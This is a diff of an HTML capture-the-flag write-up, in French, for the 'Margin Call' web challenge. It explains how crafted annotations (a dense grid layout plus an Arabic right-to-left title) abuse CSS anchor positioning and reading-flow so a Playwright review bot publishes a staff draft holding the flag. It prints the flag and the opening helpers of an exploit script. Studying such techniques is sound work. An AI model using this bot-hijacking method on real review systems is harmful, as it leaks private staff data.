@@ -79,9 +79,10 @@
         <a class="kicker-pill event-pill" href="../events/bsides-2k26.html">BSides Algiers 2k26</a>
       </div>
       <h1>Margin Call</h1>
-      <p class="article-deck">Un bot Playwright de revue staff : ancrage CSS + titre RTL + container queries détournent Tab+Enter vers « Send reply » au lieu de « Save internal », publiant le brouillon contenant le flag.</p>
+      <p class="article-deck" data-lang-deck="fr">Un bot Playwright de revue staff : ancrage CSS + titre RTL + container queries détournent Tab+Enter vers « Send reply » au lieu de « Save internal », publiant le brouillon contenant le flag.</p>
+      <p class="article-deck" data-lang-deck="en" hidden>Margin Call is a whitebox web challenge by opxp, with a client service at https://web-margin-call.challenges.bsides.shellmates.club and a staff portal at https://review-web-margin-call.challenges.bsides.shellmates.club. The…</p>
       <div class="article-meta">
-        <span class="meta-item"><svg class="meta-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><circle cx="12" cy="12" r="9"/><path d="M12 7v5l3 2"/></svg>7 min read</span>
+        <span class="meta-item"><svg class="meta-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><circle cx="12" cy="12" r="9"/><path d="M12 7v5l3 2"/></svg>9 min read</span>
         <span class="meta-item">challenge by <strong>opxp</strong></span>
         <span class="status status-solved"><span class="status-dot"></span>Flag captured</span>
       </div>
@@ -93,15 +94,14 @@
 <aside class="article-side" aria-label="Table of contents">
   <div class="toc-card">
     <div class="toc-head"><span class="toc-dot"></span> On this page</div>
-    <ul class="toc-list"><li><a href="#contexte-et-enonce">Contexte et énoncé</a></li><li><a href="#analyse-du-code-fourni">Analyse du code fourni</a><ul class="toc-list"><li><a href="#ce-que-fait-le-bot">Ce que fait le bot</a></li><li><a href="#le-mecanisme-css-anchor-positioning-reading-flow">Le mécanisme CSS : anchor positioning + reading-flow</a></li></ul></li><li><a href="#demarche-pas-a-pas">Démarche pas à pas</a><ul class="toc-list"><li><a href="#1-reproduire-le-worker-localement">1. Reproduire le worker localement</a></li><li><a href="#2-lastuce-rtl-pour-deplacer-lepingle-a-droite">2. L&rsquo;astuce RTL pour déplacer l&rsquo;épingle à droite</a></li><li><a href="#3-exploiter-le-service-distant">3. Exploiter le service distant</a></li></ul></li><li><a href="#resolution-flag">Résolution / flag</a></li><li><a href="#pourquoi-ca-marche-lecons-debutant">Pourquoi ça marche / leçons débutant</a></li></ul>
-    <a class="toc-top" href="#top">Back to top ↑</a>
+    <div class="toc-block" data-lang-toc="fr"><ul class="toc-list"><li><a href="#le-bot-le-formulaire-et-le-premier-bouton">Le bot, le formulaire et le premier bouton</a></li><li><a href="#le-css-qui-inverse-lordre-de-tabulation">Le CSS qui inverse l&rsquo;ordre de tabulation</a></li><li><a href="#provoquer-les-deux-debordements-avec-six-annotations">Provoquer les deux débordements avec six annotations</a></li><li><a href="#le-script-dexploitation">Le script d&rsquo;exploitation</a></li><li><a href="#sur-le-service-distant">Sur le service distant</a></li></ul><a class="toc-top" href="#top">Back to top ↑</a></div><div class="toc-block" data-lang-toc="en" hidden><ul class="toc-list"><li><a href="#en-the-bot-the-form-and-the-first-button">The bot, the form, and the first button</a></li><li><a href="#en-the-css-that-reverses-the-tab-order">The CSS that reverses the tab order</a></li><li><a href="#en-forcing-both-overflows-with-six-annotations">Forcing both overflows with six annotations</a></li><li><a href="#en-the-exploit-script">The exploit script</a></li><li><a href="#en-against-the-remote-service">Against the remote service</a></li></ul><a class="toc-top" href="#top">Back to top ↑</a></div>
   </div>
 </aside>
     <article class="prose" id="article">
       
 <details class="toc-mobile">
   <summary><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M4 7h16M4 12h16M4 17h16"/></svg> On this page</summary>
-  <ul class="toc-list"><li><a href="#contexte-et-enonce">Contexte et énoncé</a></li><li><a href="#analyse-du-code-fourni">Analyse du code fourni</a><ul class="toc-list"><li><a href="#ce-que-fait-le-bot">Ce que fait le bot</a></li><li><a href="#le-mecanisme-css-anchor-positioning-reading-flow">Le mécanisme CSS : anchor positioning + reading-flow</a></li></ul></li><li><a href="#demarche-pas-a-pas">Démarche pas à pas</a><ul class="toc-list"><li><a href="#1-reproduire-le-worker-localement">1. Reproduire le worker localement</a></li><li><a href="#2-lastuce-rtl-pour-deplacer-lepingle-a-droite">2. L&rsquo;astuce RTL pour déplacer l&rsquo;épingle à droite</a></li><li><a href="#3-exploiter-le-service-distant">3. Exploiter le service distant</a></li></ul></li><li><a href="#resolution-flag">Résolution / flag</a></li><li><a href="#pourquoi-ca-marche-lecons-debutant">Pourquoi ça marche / leçons débutant</a></li></ul>
+  <div class="toc-block" data-lang-toc="fr"><ul class="toc-list"><li><a href="#le-bot-le-formulaire-et-le-premier-bouton">Le bot, le formulaire et le premier bouton</a></li><li><a href="#le-css-qui-inverse-lordre-de-tabulation">Le CSS qui inverse l&rsquo;ordre de tabulation</a></li><li><a href="#provoquer-les-deux-debordements-avec-six-annotations">Provoquer les deux débordements avec six annotations</a></li><li><a href="#le-script-dexploitation">Le script d&rsquo;exploitation</a></li><li><a href="#sur-le-service-distant">Sur le service distant</a></li></ul></div><div class="toc-block" data-lang-toc="en" hidden><ul class="toc-list"><li><a href="#en-the-bot-the-form-and-the-first-button">The bot, the form, and the first button</a></li><li><a href="#en-the-css-that-reverses-the-tab-order">The CSS that reverses the tab order</a></li><li><a href="#en-forcing-both-overflows-with-six-annotations">Forcing both overflows with six annotations</a></li><li><a href="#en-the-exploit-script">The exploit script</a></li><li><a href="#en-against-the-remote-service">Against the remote service</a></li></ul></div>
 </details>
       
 <div class="flag-panel is-solved">
@@ -111,54 +111,30 @@
     <button class="flag-copy" type="button" data-copy="shellmates{th3_m4rg1n_m4d3_th3_c4ll}"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15H4a1 1 0 0 1-1-1V4a1 1 0 0 1 1-1h10a1 1 0 0 1 1 1v1"/></svg> copy</button>
   </div>
 </div>
-      <div class="article-body">
-      <h2 id="contexte-et-enonce">Contexte et énoncé</h2>
+      <div class="article-body" data-lang-body="fr">
+<p>Margin Call est un challenge whitebox signé opxp, avec un service client sur <code>https://web-margin-call.challenges.bsides.shellmates.club</code> et un portail staff sur <code>https://review-web-margin-call.challenges.bsides.shellmates.club</code>. L&rsquo;énoncé plante le décor :</p>
 <blockquote>
 <p>our multilingual review team handles source passages and internal notes
 usually the editor knows which actions belong in the margin
 submit a case and see whether the workflow agrees</p>
 </blockquote>
-<p><strong>Auteur :</strong> opxp<br>
-<strong>Service :</strong> https://web-margin-call.challenges.bsides.shellmates.club<br>
-<strong>Portail staff :</strong> https://review-web-margin-call.challenges.bsides.shellmates.club<br>
-<strong>Tag :</strong> <code>whitebox</code></p>
-<p>L&rsquo;application <em>Marginalia</em> est une plateforme de revue éditoriale multilingue. Un client crée un dossier (« case »), y ajoute des annotations (passages sources, terminologie, contexte), puis le soumet à l&rsquo;équipe de revue. Un bot Playwright ouvre alors le dossier dans l&rsquo;interface staff (<code>/staff/cases/&lt;id&gt;</code>) et enregistre une réponse depuis l&rsquo;éditeur.</p>
-<p>Le drapeau n&rsquo;est <strong>jamais</strong> présent dans l&rsquo;interface client : il est uniquement injecté dans le brouillon préparé côté staff (<code>Internal reference: {FLAG}</code>). L&rsquo;objectif est de faire en sorte que le bot clique non pas sur « Save internal » (brouillon privé) mais sur « Send reply » (envoi au client), ce qui publiera le flag dans la conversation visible par le client.</p>
-<h2 id="analyse-du-code-fourni">Analyse du code fourni</h2>
-<p>Le zip <code>dist.zip</code> contient toute l&rsquo;application :</p>
-<ul>
-<li><code>challenge/app/main.py</code> : routes FastAPI client et staff ;</li>
-<li><code>challenge/app/templates/staff_case.html</code> et <code>case_detail.html</code> ;</li>
-<li><code>challenge/app/static/review.css</code> (interface staff) ;</li>
-<li><code>bot/worker.py</code> : le worker Playwright qui traite la file de revue ;</li>
-<li><code>docker-compose.yml</code> : services <code>web</code> (client), <code>review</code> (staff), <code>queue</code> et <code>bot</code>.</li>
-</ul>
-<h3 id="ce-que-fait-le-bot">Ce que fait le bot</h3>
-<p>Dans <code>bot/worker.py</code>, <code>review(case_id)</code> :</p>
-<ol>
-<li>se connecte sur l&rsquo;origine staff avec le compte <code>moderator</code> ;</li>
-<li>ouvre <code>/staff/cases/&lt;id&gt;</code> ;</li>
-<li>focus le textarea <code>#review-message</code> (qui contient déjà le brouillon avec le flag) ;</li>
-<li>appuie sur <strong>Tab</strong>, puis sur <strong>Enter</strong>.</li>
-</ol>
+<p>L&rsquo;application <em>Marginalia</em> est une plateforme de revue éditoriale multilingue. Un client crée un dossier (« case »), y ajoute des annotations (passages sources, terminologie, contexte), puis le soumet à l&rsquo;équipe de revue. Un bot Playwright ouvre alors le dossier dans l&rsquo;interface staff (<code>/staff/cases/&lt;id&gt;</code>) et enregistre une réponse depuis l&rsquo;éditeur. Le flag n&rsquo;est jamais présent côté client : il est injecté dans le brouillon préparé côté staff, sous la forme <code>Internal reference: {FLAG}</code>. Tout l&rsquo;enjeu est donc de faire en sorte que le bot clique sur « Send reply » plutôt que sur « Save internal », afin que ce brouillon soit publié dans la conversation visible par le client.</p>
+<h2 id="le-bot-le-formulaire-et-le-premier-bouton">Le bot, le formulaire et le premier bouton</h2>
+<p>L&rsquo;archive <code>dist.zip</code> contient l&rsquo;application complète : <code>challenge/app/main.py</code> avec les routes FastAPI client et staff, les templates <code>staff_case.html</code> et <code>case_detail.html</code>, la feuille de style <code>challenge/app/static/review.css</code>, le worker Playwright <code>bot/worker.py</code>, et un <code>docker-compose.yml</code> avec les services <code>web</code> (client), <code>review</code> (staff), <code>queue</code> et <code>bot</code>.</p>
+<p>Dans <code>bot/worker.py</code>, la fonction <code>review(case_id)</code> se connecte sur l&rsquo;origine staff avec le compte <code>moderator</code>, ouvre <code>/staff/cases/&lt;id&gt;</code>, focalise le textarea <code>#review-message</code> (qui contient déjà le brouillon avec le flag), puis appuie sur <strong>Tab</strong> avant <strong>Enter</strong> :</p>
 <div class="code-block" data-lang="python"><div class="code-head"><span class="code-lang">python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="k">await</span> <span class="n">page</span><span class="o">.</span><span class="n">locator</span><span class="p">(</span><span class="s1">&#39;#review-message&#39;</span><span class="p">)</span><span class="o">.</span><span class="n">focus</span><span class="p">()</span>
 <span class="k">await</span> <span class="n">page</span><span class="o">.</span><span class="n">keyboard</span><span class="o">.</span><span class="n">press</span><span class="p">(</span><span class="s1">&#39;Tab&#39;</span><span class="p">)</span>
 <span class="k">async</span> <span class="k">with</span> <span class="n">page</span><span class="o">.</span><span class="n">expect_response</span><span class="p">(</span><span class="k">lambda</span> <span class="n">r</span><span class="p">:</span> <span class="n">r</span><span class="o">.</span><span class="n">request</span><span class="o">.</span><span class="n">method</span> <span class="o">==</span> <span class="s1">&#39;POST&#39;</span>
         <span class="ow">and</span> <span class="n">r</span><span class="o">.</span><span class="n">url</span><span class="o">.</span><span class="n">endswith</span><span class="p">(</span><span class="sa">f</span><span class="s1">&#39;/staff/cases/</span><span class="si">{</span><span class="nb">int</span><span class="p">(</span><span class="n">case_id</span><span class="p">)</span><span class="si">}</span><span class="s1">/respond&#39;</span><span class="p">)):</span>
     <span class="k">await</span> <span class="n">page</span><span class="o">.</span><span class="n">keyboard</span><span class="o">.</span><span class="n">press</span><span class="p">(</span><span class="s1">&#39;Enter&#39;</span><span class="p">)</span></code></pre></div>
-<p>Dans <code>staff_case.html</code>, le textarea est suivi de deux boutons associés au même formulaire <code>#moderator-response</code> :</p>
+<p>Dans <code>staff_case.html</code>, le textarea est suivi de deux boutons rattachés au même formulaire <code>#moderator-response</code> :</p>
 <div class="code-block" data-lang="html"><div class="code-head"><span class="code-lang">html</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="p">&lt;</span><span class="nt">button</span> <span class="na">class</span><span class="o">=</span><span class="s">&quot;tray-btn save&quot;</span> <span class="na">type</span><span class="o">=</span><span class="s">&quot;submit&quot;</span> <span class="na">form</span><span class="o">=</span><span class="s">&quot;moderator-response&quot;</span>
         <span class="na">name</span><span class="o">=</span><span class="s">&quot;mode&quot;</span> <span class="na">value</span><span class="o">=</span><span class="s">&quot;draft&quot;</span><span class="p">&gt;&lt;</span><span class="nt">strong</span><span class="p">&gt;</span>Save internal<span class="p">&lt;/</span><span class="nt">strong</span><span class="p">&gt;</span>...<span class="p">&lt;/</span><span class="nt">button</span><span class="p">&gt;</span>
 <span class="p">&lt;</span><span class="nt">button</span> <span class="na">class</span><span class="o">=</span><span class="s">&quot;tray-btn send&quot;</span> <span class="na">type</span><span class="o">=</span><span class="s">&quot;submit&quot;</span> <span class="na">form</span><span class="o">=</span><span class="s">&quot;moderator-response&quot;</span>
         <span class="na">name</span><span class="o">=</span><span class="s">&quot;mode&quot;</span> <span class="na">value</span><span class="o">=</span><span class="s">&quot;publish&quot;</span><span class="p">&gt;&lt;</span><span class="nt">strong</span><span class="p">&gt;</span>Send reply<span class="p">&lt;/</span><span class="nt">strong</span><span class="p">&gt;</span>...<span class="p">&lt;/</span><span class="nt">button</span><span class="p">&gt;</span></code></pre></div>
-<p>En ordre DOM, « Save internal » est le premier bouton. Un simple Tab depuis le textarea sélectionne donc <code>mode=draft</code>, et <code>staff_respond()</code> insère un message avec <code>visibility='internal'</code> : le client ne voit rien. Pour que le flag fuite, il faut que le focus clavier atteigne <strong>« Send reply »</strong> (<code>mode=publish</code>).</p>
-<h3 id="le-mecanisme-css-anchor-positioning-reading-flow">Le mécanisme CSS : anchor positioning + reading-flow</h3>
-<p>Le CSS <code>review.css</code> est volontairement exotique :</p>
-<ul>
-<li>chaque <code>.context-pin</code> (les petites épingles orange dans les cartes d&rsquo;annotation et dans le résumé) porte <code>anchor-name: --review-control</code> ;</li>
-<li>quand plusieurs éléments partagent un même <code>anchor-name</code>, le navigateur choisit le <strong>dernier dans l&rsquo;ordre du DOM</strong> (ici l&rsquo;épingle de la dernière annotation) ;</li>
-<li><code>.action-tray</code> est positionné par rapport à cette ancre avec :</li>
-</ul>
+<p>En ordre DOM, « Save internal » est le premier bouton. Un simple Tab depuis le textarea sélectionne donc <code>mode=draft</code>, et <code>staff_respond()</code> crée un message avec <code>visibility='internal'</code> : le client ne voit rien. Pour que le flag fuite, il faut que le focus clavier atteigne <strong>« Send reply »</strong> (<code>mode=publish</code>). Autrement dit, il faut manipuler l&rsquo;ordre de tabulation de l&rsquo;interface staff à partir de données que nous contrôlons, puisque ce sont nos annotations qui sont rendues dans la page.</p>
+<h2 id="le-css-qui-inverse-lordre-de-tabulation">Le CSS qui inverse l&rsquo;ordre de tabulation</h2>
+<p>La feuille <code>review.css</code> utilise deux fonctionnalités CSS récentes de façon très volontaire. D&rsquo;abord, chaque <code>.context-pin</code> — les petites épingles orange dans les cartes d&rsquo;annotation et dans le résumé — porte <code>anchor-name: --review-control</code>. Quand plusieurs éléments partagent un même <code>anchor-name</code>, le navigateur retient le dernier dans l&rsquo;ordre du DOM, ici l&rsquo;épingle de la dernière annotation. La barre d&rsquo;actions est ensuite positionnée par rapport à cette ancre :</p>
 <div class="code-block" data-lang="css"><div class="code-head"><span class="code-lang">css</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="p">.</span><span class="nc">action-tray</span><span class="p">{</span>
 <span class="w">  </span><span class="k">position</span><span class="p">:</span><span class="w"> </span><span class="kc">fixed</span><span class="p">;</span>
 <span class="w">  </span><span class="n">position-anchor</span><span class="p">:</span><span class="w"> </span><span class="o">--</span><span class="n">review-control</span><span class="p">;</span>
@@ -174,11 +150,10 @@ submit a case and see whether the workflow agrees</p>
 <span class="p">@</span><span class="k">container</span><span class="w"> </span><span class="nt">anchored</span><span class="o">(</span><span class="nt">fallback</span><span class="o">:</span><span class="w"> </span><span class="nt">flip-block</span><span class="w"> </span><span class="nt">flip-inline</span><span class="o">)</span><span class="p">{</span>
 <span class="w">  </span><span class="p">.</span><span class="nc">action-row</span><span class="p">{</span><span class="k">flex-direction</span><span class="p">:</span><span class="kc">row-reverse</span><span class="p">}</span>
 <span class="p">}</span></code></pre></div>
-<p><code>reading-flow: flex-visual</code> indique au navigateur que l&rsquo;ordre de tabulation suit l&rsquo;ordre <strong>visuel</strong> du flex, pas l&rsquo;ordre DOM. Si la barre d&rsquo;actions est placée en fallback <code>flip-block flip-inline</code>, elle passe en <code>row-reverse</code> et « Send reply » devient le premier bouton atteignable au Tab. Le bot appuiera donc sur <code>mode=publish</code>.</p>
-<h2 id="demarche-pas-a-pas">Démarche pas à pas</h2>
-<h3 id="1-reproduire-le-worker-localement">1. Reproduire le worker localement</h3>
-<p>J&rsquo;ai d&rsquo;abord lancé l&rsquo;app en local avec Docker/uvicorn et testé la page staff dans Chromium 143+/Playwright 1.57 (la version du Dockerfile). Premier constat : avec des annotations simples, Tab sélectionne bien « Save internal ».</p>
-<p>La difficulté est de comprendre comment forcer le fallback composite <code>flip-block flip-inline</code>. La grille des annotations est :</p>
+<p><code>reading-flow: flex-visual</code> indique au navigateur que l&rsquo;ordre de tabulation suit l&rsquo;ordre <strong>visuel</strong> du flex, pas l&rsquo;ordre DOM. Si la barre d&rsquo;actions se retrouve dans le fallback composite <code>flip-block flip-inline</code>, la règle <code>@container anchored(fallback: flip-block flip-inline)</code> s&rsquo;applique, <code>.action-row</code> passe en <code>row-reverse</code>, et « Send reply » devient le premier bouton atteignable au Tab. Le bot appuiera donc sur <code>mode=publish</code> et publiera le brouillon contenant le flag.</p>
+<h2 id="provoquer-les-deux-debordements-avec-six-annotations">Provoquer les deux débordements avec six annotations</h2>
+<p>La première étape a été de reproduire le worker en local avec Docker/uvicorn et de tester la page staff dans Chromium 143+ avec Playwright 1.57, la version du Dockerfile. Avec des annotations simples, Tab sélectionne bien « Save internal » : rien ne se passe. Il faut comprendre comment forcer précisément le fallback composite <code>flip-block flip-inline</code>, et non un simple <code>flip-block</code>.</p>
+<p>La grille des annotations est définie ainsi :</p>
 <div class="code-block" data-lang="css"><div class="code-head"><span class="code-lang">css</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="p">.</span><span class="nc">reference-cards</span><span class="p">{</span>
 <span class="w">  </span><span class="k">display</span><span class="p">:</span><span class="k">grid</span><span class="p">;</span>
 <span class="w">  </span><span class="k">grid-template-columns</span><span class="p">:</span><span class="nf">repeat</span><span class="p">(</span><span class="mi">2</span><span class="p">,</span><span class="nf">minmax</span><span class="p">(</span><span class="mi">0</span><span class="p">,</span><span class="mi">1</span><span class="n">fr</span><span class="p">));</span>
@@ -186,36 +161,137 @@ submit a case and see whether the workflow agrees</p>
 <span class="w">  </span><span class="err">...</span>
 <span class="p">}</span>
 <span class="p">.</span><span class="nc">reference-snippet</span><span class="o">[</span><span class="nt">data-kind</span><span class="o">=</span><span class="s2">&quot;source&quot;</span><span class="o">]</span><span class="p">{</span><span class="k">grid-column</span><span class="p">:</span><span class="n">span</span><span class="w"> </span><span class="mi">2</span><span class="p">}</span></code></pre></div>
-<p>Les types <code>terminology</code> et <code>context</code> occupent une colonne, <code>source</code> occupe les deux. Pour que <strong>la dernière annotation du DOM</strong> (celle qui sert d&rsquo;ancre) soit tout en haut du viewport, on envoie six annotations dans cet ordre :</p>
-<ol>
-<li><code>terminology</code></li>
-<li><code>source</code></li>
-<li><code>source</code></li>
-<li><code>source</code></li>
-<li><code>source</code></li>
-<li><code>context</code></li>
-</ol>
-<p>Avec <code>grid-auto-flow: row dense</code>, la sixième annotation (<code>context</code>, 1 colonne) est replacée dans le trou de la première rangée, colonne 2 : elle se retrouve en haut à droite. Son épingle est vers <code>y = 121</code>, donc la position préférée « above » de la barre d&rsquo;actions (hauteur 166 px) déborderait en haut.</p>
-<p>En revanche, sur le premier essai, le fallback utilisé était seulement <code>flip-block</code> (barre placée en dessous de l&rsquo;ancre) : la barre faisait 224 px et tenait encore à droite dans le viewport de 1000 px (Playwright lance Chromium avec <code>--hide-scrollbars</code>, donc largeur utile 1000 px et pas 985 px). Or la container query demande précisément <strong><code>flip-block flip-inline</code></strong> (les deux flips). Il fallait donc aussi provoquer un débordement horizontal.</p>
-<h3 id="2-lastuce-rtl-pour-deplacer-lepingle-a-droite">2. L&rsquo;astuce RTL pour déplacer l&rsquo;épingle à droite</h3>
-<p>Dans <code>staff_case.html</code>, chaque titre d&rsquo;annotation est rendu avec <code>dir="auto"</code> :</p>
+<p>Les types <code>terminology</code> et <code>context</code> occupent une colonne, tandis que <code>source</code> occupe les deux. Pour que la dernière annotation du DOM (celle qui sert d&rsquo;ancre) se retrouve tout en haut du viewport, on envoie six annotations dans cet ordre : <code>terminology</code>, puis quatre <code>source</code>, puis <code>context</code>. Avec <code>grid-auto-flow: row dense</code>, la sixième annotation (<code>context</code>, une colonne) est replacée dans le trou de la première rangée, colonne 2 : elle se retrouve en haut à droite. Son épingle est vers <code>y = 121</code>, si bien que la position préférée « above » de la barre d&rsquo;actions (haute de 166 px) déborderait en haut. Le fallback <code>flip-block</code> s&rsquo;applique donc et place la barre sous l&rsquo;ancre.</p>
+<p>Mais sur le premier essai, ce fallback <code>flip-block</code> seul ne déclenchait pas la container query. La barre faisait 224 px de large et tenait encore à droite dans le viewport de 1000 px (Playwright lance Chromium avec <code>--hide-scrollbars</code>, d&rsquo;où une largeur utile de 1000 px et non 985 px). Il fallait donc aussi provoquer un débordement horizontal.</p>
+<p>Le levier vient de <code>dir="auto"</code> sur le titre de chaque annotation dans <code>staff_case.html</code> :</p>
 <div class="code-block" data-lang="html"><div class="code-head"><span class="code-lang">html</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="p">&lt;</span><span class="nt">header</span> <span class="na">class</span><span class="o">=</span><span class="s">&quot;reference-heading&quot;</span> <span class="na">dir</span><span class="o">=</span><span class="s">&quot;auto&quot;</span><span class="p">&gt;</span>
   <span class="p">&lt;</span><span class="nt">span</span> <span class="na">class</span><span class="o">=</span><span class="s">&quot;context-pin&quot;</span><span class="p">&gt;&lt;/</span><span class="nt">span</span><span class="p">&gt;</span>
   <span class="p">&lt;</span><span class="nt">span</span> <span class="na">class</span><span class="o">=</span><span class="s">&quot;reference-title&quot;</span><span class="p">&gt;</span>{{ mark.heading }}<span class="p">&lt;/</span><span class="nt">span</span><span class="p">&gt;</span>
 <span class="p">&lt;/</span><span class="nt">header</span><span class="p">&gt;</span></code></pre></div>
-<p>Si le titre de la dernière annotation est en <strong>arabe</strong>, <code>dir="auto"</code> passe le header en RTL ; l&rsquo;épingle (premier élément flex) se retrouve alors collée au bord <strong>droit</strong> de la carte, vers <code>x ≈ 915</code>. La barre d&rsquo;actions placée à droite de l&rsquo;ancre déborderait (<code>929 + 224 &gt; 1000</code>), et le fallback composite <code>flip-block flip-inline</code> devient le seul valide. La <code>@container anchored(fallback: flip-block flip-inline)</code> s&rsquo;active, <code>.action-row</code> passe en <code>row-reverse</code>, et Tab depuis <code>#review-message</code> atteint « Send reply ».</p>
-<p>Vérification locale dans Chromium/Playwright (version 143.0.7499.4 du Dockerfile) : la barre est en <code>row-reverse</code>, le focus après Tab a <code>value="publish"</code>, et l&rsquo;Enter du bot publie le brouillon staff côté client.</p>
-<h3 id="3-exploiter-le-service-distant">3. Exploiter le service distant</h3>
-<p>Le script <code>challenges/web/margin-call/solve.py</code> :</p>
-<ol>
-<li>crée un compte client aléatoire ;</li>
-<li>crée un dossier avec les 6 annotations ci-dessus, dont la dernière avec le titre arabe <code>نص عربي</code> ;</li>
-<li>soumet le dossier à la file de revue ;</li>
-<li>attend que le bot le traite et poll la page client <code>/cases/&lt;id&gt;</code> à la recherche de <code>shellmates{...}</code>.</li>
-</ol>
+<p>Si le titre de la dernière annotation est en arabe, <code>dir="auto"</code> passe le header en RTL ; l&rsquo;épingle, premier élément flex, se retrouve alors collée au bord <strong>droit</strong> de la carte, vers <code>x ≈ 915</code>. La barre d&rsquo;actions placée à droite de l&rsquo;ancre déborderait (<code>929 + 224 &gt; 1000</code>), et le fallback composite <code>flip-block flip-inline</code> devient le seul valide. La <code>@container anchored(fallback: flip-block flip-inline)</code> s&rsquo;active, <code>.action-row</code> passe en <code>row-reverse</code>, et Tab depuis <code>#review-message</code> atteint « Send reply ». La vérification locale dans Chromium/Playwright 143.0.7499.4 confirme que la barre est en <code>row-reverse</code>, que le focus après Tab a pour valeur <code>publish</code>, et que l&rsquo;Enter du bot publie le brouillon staff côté client.</p>
+<h2 id="le-script-dexploitation">Le script d&rsquo;exploitation</h2>
+<p>Le script <code>challenges/web/margin-call/solve.py</code> automatise la chaîne complète : création d&rsquo;un compte client aléatoire, création d&rsquo;un dossier, ajout des six annotations (la dernière avec le titre arabe <code>نص عربي</code>), soumission à la file de revue, puis polling de la page client <code>/cases/&lt;id&gt;</code> à la recherche de <code>shellmates{...}</code>.</p>
+<div class="code-block" data-lang="python"><div class="code-head"><span class="code-lang">python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="ch">#!/usr/bin/env python3</span>
+<span class="sd">&quot;&quot;&quot;Margin Call (web, id 70) — exploit du bot de revue via CSS reading-flow.</span>
+
+<span class="sd">Principe :</span>
+<span class="sd">  - On crée un compte client, un cas avec 6 annotations.</span>
+<span class="sd">  - Le worker (Playwright, Chromium &gt;= 143) ouvre /staff/cases/&lt;id&gt;, focalise</span>
+<span class="sd">    #review-message, appuie sur Tab puis Entrée.</span>
+<span class="sd">  - La barre d&#39;actions (.action-tray) est ancrée (CSS anchor positioning) au</span>
+<span class="sd">    DERNIER .context-pin de la page (dernière annotation, ordre DOM).</span>
+<span class="sd">    Avec une grille dense et une dernière annotation placée dans la case</span>
+<span class="sd">    en haut à droite, la position préférée « top right » déborde en haut :</span>
+<span class="sd">    le fallback flip-block s&#39;applique.</span>
+<span class="sd">    La @container anchored(fallback: ...) passe alors .action-row en</span>
+<span class="sd">    row-reverse, et reading-flow:flex-visual inverse l&#39;ordre de tabulation :</span>
+<span class="sd">    Tab depuis le textarea atteint « Send reply » (mode=publish) au lieu de</span>
+<span class="sd">    « Save internal » (mode=draft).</span>
+<span class="sd">  - Le bot publie donc le brouillon préparé côté staff, qui contient le flag,</span>
+<span class="sd">    dans la conversation visible par le client.</span>
+<span class="sd">&quot;&quot;&quot;</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">re</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">sys</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">time</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">secrets</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">requests</span>
+
+<span class="n">BASE</span> <span class="o">=</span> <span class="s2">&quot;https://web-margin-call.challenges.bsides.shellmates.club&quot;</span>
+<span class="n">SESSION</span> <span class="o">=</span> <span class="n">requests</span><span class="o">.</span><span class="n">Session</span><span class="p">()</span>
+<span class="n">SESSION</span><span class="o">.</span><span class="n">headers</span><span class="p">[</span><span class="s2">&quot;User-Agent&quot;</span><span class="p">]</span> <span class="o">=</span> <span class="s2">&quot;Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/148.0 Safari/537.36&quot;</span>
+
+<span class="k">def</span><span class="w"> </span><span class="nf">token_from</span><span class="p">(</span><span class="n">html</span><span class="p">:</span> <span class="nb">str</span><span class="p">)</span> <span class="o">-&gt;</span> <span class="nb">str</span><span class="p">:</span>
+    <span class="n">m</span> <span class="o">=</span> <span class="n">re</span><span class="o">.</span><span class="n">search</span><span class="p">(</span><span class="sa">r</span><span class="s1">&#39;name=&quot;token&quot; value=&quot;([^&quot;]+)&quot;&#39;</span><span class="p">,</span> <span class="n">html</span><span class="p">)</span>
+    <span class="k">if</span> <span class="ow">not</span> <span class="n">m</span><span class="p">:</span>
+        <span class="k">raise</span> <span class="ne">RuntimeError</span><span class="p">(</span><span class="s2">&quot;CSRF token introuvable&quot;</span><span class="p">)</span>
+    <span class="k">return</span> <span class="n">m</span><span class="o">.</span><span class="n">group</span><span class="p">(</span><span class="mi">1</span><span class="p">)</span>
+
+<span class="k">def</span><span class="w"> </span><span class="nf">get</span><span class="p">(</span><span class="n">path</span><span class="p">):</span>
+    <span class="n">r</span> <span class="o">=</span> <span class="n">SESSION</span><span class="o">.</span><span class="n">get</span><span class="p">(</span><span class="n">BASE</span> <span class="o">+</span> <span class="n">path</span><span class="p">,</span> <span class="n">timeout</span><span class="o">=</span><span class="mi">20</span><span class="p">)</span>
+    <span class="n">r</span><span class="o">.</span><span class="n">raise_for_status</span><span class="p">()</span>
+    <span class="k">return</span> <span class="n">r</span>
+
+<span class="k">def</span><span class="w"> </span><span class="nf">post</span><span class="p">(</span><span class="n">path</span><span class="p">,</span> <span class="n">data</span><span class="p">,</span> <span class="n">allow_redirects</span><span class="o">=</span><span class="kc">True</span><span class="p">):</span>
+    <span class="n">r</span> <span class="o">=</span> <span class="n">SESSION</span><span class="o">.</span><span class="n">post</span><span class="p">(</span><span class="n">BASE</span> <span class="o">+</span> <span class="n">path</span><span class="p">,</span> <span class="n">data</span><span class="o">=</span><span class="n">data</span><span class="p">,</span> <span class="n">timeout</span><span class="o">=</span><span class="mi">20</span><span class="p">,</span> <span class="n">allow_redirects</span><span class="o">=</span><span class="n">allow_redirects</span><span class="p">)</span>
+    <span class="k">return</span> <span class="n">r</span>
